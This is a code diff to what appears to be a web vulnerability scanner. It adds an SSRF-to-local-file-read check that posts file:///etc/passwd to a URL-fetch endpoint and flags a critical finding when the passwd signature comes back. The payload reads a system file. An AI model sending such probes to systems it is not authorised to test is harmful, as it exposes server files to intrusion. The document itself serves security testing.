@@ -433,6 +433,27 @@ def _try_generic_endpoint(base: str, ep: dict, hdrs: dict, trace: list) -> list:
                 "confirmed": True,
             })
 
+    # ---- LFI via file:// scheme (SSRF → local file read) ----
+    # A server-side fetcher that accepts file:// reads local files. We send
+    # file:///etc/passwd and confirm ONLY on the unmistakable passwd signature
+    # (root:x:0:0:) reflected back — no false positives from a generic 200/302.
+    lfi_body = ep["body"]("file:///etc/passwd")
+    rl = _post(url_ep, lfi_body, hdrs)
+    if rl is not None:
+        lt = rl.text or ""
+        trace.append(f"  file:// → {rl.status_code}")
+        if re.search(r"root:.*?:0:0:", lt) or re.search(r"^root:[^\n]*:0:0:", lt, re.MULTILINE):
+            findings.append({
+                "type": "lfi_file_scheme",
+                "severity": "critical",
+                "url": url_ep,
+                "param": "url",
+                "evidence": (f"Server fetched file:///etc/passwd via {ep['desc']} and "
+                             f"reflected its contents (root:…:0:0: present) — local "
+                             f"file read through the URL-fetch sink."),
+                "confirmed": True,
+            })
+
     return findings
 
 
